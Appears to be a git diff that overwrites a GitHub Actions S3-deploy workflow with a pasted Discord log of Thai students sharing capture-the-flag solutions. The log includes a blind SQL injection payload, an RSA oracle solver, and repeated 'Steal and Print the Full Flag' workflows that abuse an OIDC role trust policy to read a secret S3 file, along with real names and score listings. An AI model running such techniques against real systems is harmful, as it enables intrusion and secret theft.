@@ -1,43 +1,425 @@
-name: Deploy Static Website to S3
+PNae
+_pnae
+ทำไงวะไอเหี้ย
+
+Reventhanz — 6/23/2025 6:24 PM
+Image
+Reventhanz — 7/11/2025 11:58 PM
+มาๆ
+อีก1นาทีนิดๆ
+F1R$T — 7/12/2025 12:05 AM
+เดี๋ยวนะ ไม่มี crypto เลยออ
+Reventhanz — 7/12/2025 12:09 AM
+Image
+Reventhanz — 7/12/2025 1:11 AM
+ล่มหรอ
+ทำไมกุเข้าไม่ได้
+@Silent
+Reventhanz — 7/12/2025 1:28 AM
+Image
+ขอแนวทางไปต่อหน่อยงับ
+Reventhanz — 7/12/2025 1:44 AM
+ได้ละง่ายจัด
+Silent
+
+ — 7/12/2025 2:08 AM
+ง่ายดิ
+เพรราะมันบัค
+ตอนนี้แก้ละ
+ลองเล่นดูใหม่ดิ
+มึงไม่ได้พูดคำนี้แน่นอน
+Reventhanz — 7/12/2025 3:00 AM
+Look closely — why is the program not producing any output???
+Reventhanz — 7/12/2025 3:20 AM
+mobile ได้ละ
+ไหน hint ฟรีกุอะ
+พิมละไม่ช่วยควยไรเลย
+Reventhanz — 7/12/2025 5:00 AM
+Image
+นอนละไอ่สัส
+ไผ่
+
+ — 7/12/2025 2:21 PM
+ยังไงวะ
+Image
+Reventhanz — 8/5/2025 10:25 AM
+@Blue Team วันนี่เดะมีไฟล์มาให้วิเคราะห์นะ
+บิ๊ก — 8/14/2025 1:08 PM
+https://teams.microsoft.com/l/meetup-join/19%3Ameeting_MTk1YTQxMTItYjAyOS00NDA3LWI4NGEtNzVjZmEyY2NkYWIw%40thread.v2/0?context=%7B"Tid"%3A"6f9d6451-ab20-4353-b585-7f7b9836eda4"%2C"Oid"%3A"599caa70-3f51-4fce-b3d5-076175cfcca8"%7D
+Microsoft Teams
+Image
+บิ๊ก — 8/25/2025 8:21 PM
+https://member.ctfad.live/index/invite.aspx?id=Njg0SFNUOkJpZ0pvc1RIOjpBTVZFT0pYQU4zOkJRVTE0TFVQUTE=
+@Silent
+สาม — 8/30/2025 4:03 PM
+https://drive.google.com/drive/folders/1TDaIN4bDtxzMbSX2Cq71w6J1lIHBtHBO?usp=sharing
+Google Drive: Sign-in
+Access Google Drive with a Google account (for personal use) or Google Workspace account (for business use).
+Reventhanz — Yesterday at 11:38 AM
+ห้องนี้นะ ห้องแข่ง @everyone
+รายงานความพร้อม
+E3จงเจริญ — Yesterday at 11:41 AM
+รับทราบครับพี่โอเว่น
+แม็กซ์นั่ม — 10:01 AM
+#!/usr/bin/env python3
+"""
+extract_timed_sqli.py
+Parses webserver access logs that contain time-based SQLi probes similar to:
+GET /books.php?lang=th' AND (SELECT 7694 FROM (SELECT (SLEEP(5-(IF(ORD(MID((SELECT IFNULL(CAST(secret_key AS NCHAR),0x20) FROM ctf_db.flag ORDER BY secret_key LIMIT 0,1),1,1))>323,0,5)))...
+Expand
+log.py
+8 KB
+แม็กซ์นั่ม — 10:01 AM
+code forensic ข้อ bind me แต่อย่าพึ่งเอาไปอัพนะครับ เดี๋ยวแตก
+ไผ่
+
+ — 10:05 AM
+777766633333777777773377799777
+Image
+network legacy
+Reventhanz — 10:10 AM
+ใจเย็นๆนะ
+ทิ้งห่างกันหน่อย
+E3จงเจริญ — 10:21 AM
+ข้อ reverse ข้อ 2 ครับ
+gdb -q challenge
+break g_strcmp0
+run
+สาม — 10:47 AM
+#!/usr/bin/env python3
+# (เราไม่ต้องใช้ sys แล้ว)
+from pwn import *
+
+# --- คัดลอก FATES และ FALSE_FATES มาจาก chal.py ---
+# (เรายังต้องใช้ตารางนี้เพื่อ Brute-force)
+Expand
+solver.py
+9 KB
+Image
+Image
+สาม — 11:03 AM
+ข้อ 8 crypto ครับ
+ของข้อ 8 ครับ
+#!/usr/bin/env python3
+import sys
+import re # (เราต้องใช้ Regex)
+from pwn import *
+
+# --- คัดลอก FATES และ FALSE_FATES มาจาก chal.py ---
+Expand
+solver.py
+11 KB
+F1R$T — 11:04 AM
+oracle_of_evenness
+Image
+Image
+python3 - <<'PY'
+วางค่า FLAG_CIPHERTEXT_HEX และ N ที่คุณได้จากคำสั่ง info
+cflag_hex = "68569f09a156694a0028e99e12734948acbb2b32bf4a9d0f07afeed3ec782248bd96fe850d096dac49986988cf69fc1ffea1c8cd21884e8563479416d7969e7e31d26d7c4f0cde8d67c2c4d2dd340c4148144d83d64b6fc72b44e4d9dbfc167f33940d1317cd8b1946984b587038f63e8849812c292841605ab5c48f6bb86f2b"
+n = int("102499858201143770834012164565224225508254307415313179025320634201437003909735757007763640224778735949873364758331143121066936765346758972036409405820673926496379547014539586751208201778105530468223391092940232279971573084575875248558692788711310209378738536996873896463932819172106702319019706410137014964739")
+e = 65537
+
+c = int(cflag_hex, 16)
+cprime = (c * pow(2, e, n)) % n
+print(format(cprime, 'x'))   # พิมพ์เป็น hex (ไม่มี 0x)
+PY
+F1R$T — 11:24 AM
+Image
+Reventhanz — 11:29 AM
+python .\parse_logs.py "C:\Users\WINDOWS 11\Downloads\log.txt" > txt.txt
+#!/usr/bin/env python3
+"""
+extract_timed_sqli.py
+Parses webserver access logs that contain time-based SQLi probes similar to:
+GET /books.php?lang=th' AND (SELECT 7694 FROM (SELECT (SLEEP(5-(IF(ORD(MID((SELECT IFNULL(CAST(secret_key AS NCHAR),0x20) FROM ctf_db.flag ORDER BY secret_key LIMIT 0,1),1,1))>323,0,5)))...
+Expand
+message.txt
+8 KB
+ข้อ Blind me
+F1R$T — 11:29 AM
+python3 - <<'PY'
+วางค่า M ที่ oracle คืนมา (เป็นจำนวนเต็ม)
+M = <วางเลข Decrypted integer ที่ได้ที่นี่>
+
+modulus N เดียวกับในคำสั่ง info
+n = 102499858201143770834012164565224225508254307415313179025320634201437003909735757007763640224778735949873364758331143121066936765346758972036409405820673926496379547014539586751208201778105530468223391092940232279971573084575875248558692788711310209378738536996873896463932819172106702319019706410137014964739
+
+หาอินเวอร์สของ 2 mod n แล้วคำนวณ flag
+inv2 = pow(2, -1, n)
+flag_int = (M * inv2) % n
+
+แปลงเป็น bytes (big-endian)
+flag_bytes = flag_int.to_bytes((flag_int.bit_length() + 7)//8, "big")
+
+แสดงผลเป็น hex ทั้งหมด และรูปแบบ STDIO{hex} (หรือเอาไปแปลงเพิ่มเติมถ้าจำเป็น)
+hexflag = flag_bytes.hex()
+print("FLAG (hex):", hexflag)
+print("ส่งในรูปแบบที่โจทย์ต้องการ เช่น:")
+print("STDIO{" + hexflag + "}")
+หากต้องการลอง decode เป็น utf-8 ให้ลอง uncomment บรรทัดล่าง
+print("try utf-8:", flag_bytes.decode('utf-8', errors='replace'))
+PY
+แม็กซ์นั่ม — 11:51 AM
+https://github.com/hugsy/gef  ต้องโหลดอันนี้ก่อนนะครับ
+GitHub
+GitHub - hugsy/gef: GEF (GDB Enhanced Features) - a modern experien...
+GEF (GDB Enhanced Features) - a modern experience for GDB with advanced debugging capabilities for exploit devs & reverse engineers on Linux - hugsy/gef
+GEF (GDB Enhanced Features) - a modern experience for GDB with advanced debugging capabilities for exploit devs & reverse engineers on Linux - hugsy/gef
+พีเน — 12:38 PM
+CLOUD 🍰 Ghost in the Bucket
+
+เข้า https://ghost-in-the-bucket.storage.googleapis.com/?versions=false
+แล้วดู config.js หาเลข generation
+https://ghost-in-the-bucket.storage.googleapis.com/config.js?generation= เลข generation ของเวอร์ชั่นเดิม 
+เพชร — 1:00 PM
+https://outhorseyourstego.com/
+F1R$T — 1:52 PM
+#!/usr/bin/env python3
+import sys
+import re
+from pwn import *
+from Crypto.Util.number import long_to_bytes, bytes_to_long
+Expand
+message.txt
+10 KB
+แม็กซ์นั่ม — 3:02 PM
+name: Get The Flag
 
 on:
   push:
     branches: [ main ]
-  workflow_dispatch:  # Allows manual triggering
+  workflow_dispatch:
 
-# OIDC permissions for keyless authentication
 permissions:
   id-token: write
   contents: read
 
 jobs:
-  deploy:
+  exploit:
     runs-on: ubuntu-latest
 
     steps:
-    - name: Checkout repository
-      uses: actions/checkout@v3
+    
+name: Checkout repository
+    uses: actions/checkout@v3
 
-    # OIDC/IRSA Authentication - No more access keys!
-    - name: Configure AWS credentials via OIDC
+    # ขั้นตอนนี้จะสำเร็จ เพราะ Trust Policy อนุญาตให้ Repository ของคุณ Assume Role ได้
+    
+name: Assume Target AWS Role
+    uses: aws-actions/configure-aws-credentials@v4
+    with:
+      role-to-assume: "arn:aws:iam::694502195928:role/admin-godmode-flag-reader-lol-698875"
+      role-session-name: Hacker-Session-${{ github.run_id }}
+      aws-region: "ap-southeast-1"
+
+    # ขั้นตอนการขโมย Flag
+    
+name: Steal and Print the Full Flag
+    run: |
+      echo "Attempting to read the secret flag from S3..."
+      # 1. Copy the flag file from the secret S3 bucket
+      aws s3 cp s3://oh-i-really-do-care/flag.txt .
+      # 2. Print the full content of the file before it is masked
+      echo "--- FLAG CONTENT ---"
+      cat flag.txt 
+      echo "--- END FLAG ---"
+      # (คุณไม่จำเป็นต้องมีคำสั่ง deploy หรือคำสั่ง perl mask)
+แม็กซ์นั่ม — 3:02 PM
+อันนี้เป็น workflow ของ CLOUD 🍰 Oh, I Don't Care ☁️
+แม็กซ์นั่ม — 3:03 PM
+Image
+chokun — 3:48 PM
+name: Get The Flag
+
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+
+permissions:
+  id-token: write
+  contents: read
+
+jobs:
+  exploit:
+    runs-on: ubuntu-latest
+    steps:
+      # 1. เพิ่มขีด "-" หน้า step แรก
+      
+name: Checkout repository
+      uses: action/checkout@v3 # (ลบ "," ออก)
+
+      # 2. เพิ่มขีด "-" หน้า step ที่สอง
+      # (ขั้นตอนนี้จะสำเร็จ เพราะ Trust Policy อนุญาตให้ Repository ของคุณ Assume Role ได้)
+      
+name: Assume Target AWS Role
       uses: aws-actions/configure-aws-credentials@v4
       with:
         role-to-assume: "arn:aws:iam::694502195928:role/admin-godmode-flag-reader-lol-698875"
-        role-session-name: GitHubActions-Backend-${{ github.run_id }}
-        aws-region: "ap-southeast-1"
-        
-    # Read flag from the S3 Storage.
-    - name: Read flag from the secret storage
-      run: |
-        aws s3 cp s3://oh-i-really-do-care/flag.txt .
-        # Mask the SHA256 portion with XXXXXXXXXXXXXXX
-        perl -i -pe 's/(STDIO2025_\d+)\{([0-9A-Fa-f]{3})([0-9A-Fa-f]+)\}/$1."{".$2.("X"x length($3))."}"/ge' flag.txt
+        role-session-name: Hacker-Session-${{ github.run_id }}
+        aws-region: "ap-southeast-1" # (ลบ "," ออก)
 
-    # # Deploy to S3 bucket - directly sync the repository contents
-    # - name: Deploy to S3
-    #   run: |
-    #     aws s3 sync ./ s3://oh-i-dont-care/ \
-    #       --delete \
-    #       --exclude ".git/*" \
-    #       --exclude ".github/*" \
-    #       --exclude "README.md" 
+      # 3. เพิ่มขีด "-" หน้า step ที่สาม
+      # (ขั้นตอนการขโมย Flag)
+      
+name: Steal and Print the Full Flag
+      run: |
+        echo "Attempting to read the secret flag from S3..."# 1. Copy the flag file from the secret S3 bucket
+        aws s3 cp s3://oh-i-really-do-care/flag.txt .# 2. Print the full content of the file before it is masked
+        echo "--- FLAG CONTENT ---"
+        cat flag.txt 
+        echo "--- END FLAG ---"
+E3จงเจริญ — 3:54 PM
+17 Altern0 นนร.วรวรรธน์ พิมพ์จารุจินดา
+สาม — 3:54 PM
+23 mfsmkzj ชญานนท์ กล้าหาญ 1313
+E3จงเจริญ — 3:55 PM
+17 Altern0 นนร.วรวรรธน์ พิมพ์จารุจินดา 1561
+อัยย์ — 3:55 PM
+32 TrAirak นนร. ตรัยรักษ์ กรัณย์สุกสี 1153
+ปาล์ม
+
+ — 3:55 PM
+37 MorpP4LM นนร.นราธิป เชตุใจ 1110 
+แพคเกจ
+
+ — 3:55 PM
+31 Hikai นนร.ปภังกร อินทร์เมือง 1161
+Reventhanz — 3:55 PM
+16    Reventhanz นนร.เพชรรัตน์ โพธิ์บึงกาฬ 1561
+F1R$T — 3:55 PM
+นนร.ดนุเดช เกษรแก้ว ชั้นปีที่ 4  𝓝𝓸𝓿𝓪 ✴ ลำดับ 15  คะแนน 1561
+ไผ่
+
+ — 3:56 PM
+44 Spiral นนร.โชตินล เศวตรักต 948
+ต้าา — 3:56 PM
+33 GT นนร.วชิรธร กิติเศวตจิต 1153
+นนท์ — 3:56 PM
+81 Supanon นนร.ศุภณัฐ​ ดวงตา​ทิพย์​ 500
+Idea — 3:57 PM
+92 Pata6576 นนร.ปรินทร์ ปัทมสิริวัฒน์ 500
+Kimochiii — 3:57 PM
+30 IiISG นนร.เวธน์วศิน แสงจันทร์ 1161
+แม็กซ์นั่ม — 3:57 PM
+51 Saigunnua นนร.ฝนหลวง อินอ่อน 948
+Jubb — 3:57 PM
+29 Banana นนร.กันตพงศ์ อินต๊ะวงค์ 1161
+chokun — 3:57 PM
+12 yAnGMaiDaiNoN นนร.คีตภัทร เพชรสุวรรณ 1609
+ก้อง — 3:59 PM
+19 SevenFrom นนร.โชคอนัน มางาม  1356
+C0rgy
+
+ — 4:01 PM
+48 C0rgy นนร.รติพงศ์ ศิลปกิจโกศล 953
+chokun — 4:01 PM
+name: Get The Flag
+
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+
+permissions:
+  id-token: write
+  contents: read
+
+jobs:
+  exploit:
+    runs-on: ubuntu-latest
+    steps:
+      # 1. เพิ่มขีด "-" หน้า step แรก
+      - name: Checkout repository
+        uses: action/checkout@v3 # (ลบ "," ออก)
+
+      # 2. เพิ่มขีด "-" หน้า step ที่สอง
+      # (ขั้นตอนนี้จะสำเร็จ เพราะ Trust Policy อนุญาตให้ Repository ของคุณ Assume Role ได้)
+      - name: Assume Target AWS Role
+        uses: aws-actions/configure-aws-credentials@v4
+        with:
+          role-to-assume: "arn:aws:iam::694502195928:role/admin-godmode-flag-reader-lol-698875"
+          role-session-name: Hacker-Session-${{ github.run_id }}
+          aws-region: "ap-southeast-1" # (ลบ "," ออก)
+
+      # 3. เพิ่มขีด "-" หน้า step ที่สาม
+      # (ขั้นตอนการขโมย Flag)
+      - name: Steal and Print the Full Flag
+        run: |
+          echo "Attempting to read the secret flag from S3..."
+          # 1. Copy the flag file from the secret S3 bucket
+          aws s3 cp s3://oh-i-really-do-care/flag.txt .
+          # 2. Print the full content of the file before it is masked
+          echo "--- FLAG CONTENT ---"
+          cat flag.txt 
+          echo "--- END FLAG ---"
+Collapse
+deploy.yml
+2 KB
+Hut — 4:02 PM
+33 NxNtaphK นนร.นนทพัทธ์ ขันคำ 1152
+บิ๊ก — 4:05 PM
+11 BigJos นนร.ศุทธวีร์ คิดมาช่วย 1787
+เพชร — 4:06 PM
+11 BigJos นนร.ศุทธวีร์ คิดมาช่วย 1787
+12 yAnGMaiDaiNoN นนร.คีตภัทร เพชรสุวรรณ 1609
+15  𝓝𝓸𝓿𝓪 ✴  นนร.ดนุเดช เกษรแก้ว  1561
+16 Reventhanz นนร.เพชรรัตน์ โพธิ์บึงกาฬ 1561
+17 Altern0 นนร.วรวรรธน์ พิมพ์จารุจินดา 1561
+19 SevenFrom นนร.โชคอนัน มางาม  1356
+23 mfsmkzj ชญานนท์ กล้าหาญ 1313
+29 Banana นนร.กันตพงศ์ อินต๊ะวงค์ 1161
+30 IiISG นนร.เวธน์วศิน แสงจันทร์ 1161
+31 Hikai นนร.ปภังกร อินทร์เมือง 1161
+32 TrAirak นนร. ตรัยรักษ์ กรัณย์สุกสี 1153
+33 GT นนร.วชิรธร กิติเศวตจิต 1153
+33 NxNtaphK นนร.นนทพัทธ์ ขันคำ 1152
+35 MorpP4LM นนร.นราธิป เชตุใจ 1113
+44 Spiral นนร.โชตินล เศวตรักต 948
+48 C0rgy นนร.รติพงศ์ ศิลปกิจโกศล 953
+51 Saigunnua นนร.ฝนหลวง อินอ่อน 948
+52 oguri_cap นนร.เพชรพชร ศรลัมภ์  913
+81 Supanon นนร.ศุภณัฐ​ ดวงตา​ทิพย์​ 500
+92 Pata6576 นนร.ปรินทร์ ปัทมสิริวัฒน์ 500
+﻿
+name: Get The Flag
+
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+
+permissions:
+  id-token: write
+  contents: read
+
+jobs:
+  exploit:
+    runs-on: ubuntu-latest
+    steps:
+      # 1. เพิ่มขีด "-" หน้า step แรก
+      - name: Checkout repository
+        uses: action/checkout@v3 # (ลบ "," ออก)
+
+      # 2. เพิ่มขีด "-" หน้า step ที่สอง
+      # (ขั้นตอนนี้จะสำเร็จ เพราะ Trust Policy อนุญาตให้ Repository ของคุณ Assume Role ได้)
+      - name: Assume Target AWS Role
+        uses: aws-actions/configure-aws-credentials@v4
+        with:
+          role-to-assume: "arn:aws:iam::694502195928:role/admin-godmode-flag-reader-lol-698875"
+          role-session-name: Hacker-Session-${{ github.run_id }}
+          aws-region: "ap-southeast-1" # (ลบ "," ออก)
+
+      # 3. เพิ่มขีด "-" หน้า step ที่สาม
+      # (ขั้นตอนการขโมย Flag)
+      - name: Steal and Print the Full Flag
+        run: |
+          echo "Attempting to read the secret flag from S3..."
+          # 1. Copy the flag file from the secret S3 bucket
+          aws s3 cp s3://oh-i-really-do-care/flag.txt .
+          # 2. Print the full content of the file before it is masked
+          echo "--- FLAG CONTENT ---"
+          cat flag.txt 
+          echo "--- END FLAG ---"
+deploy.yml
+2 KB
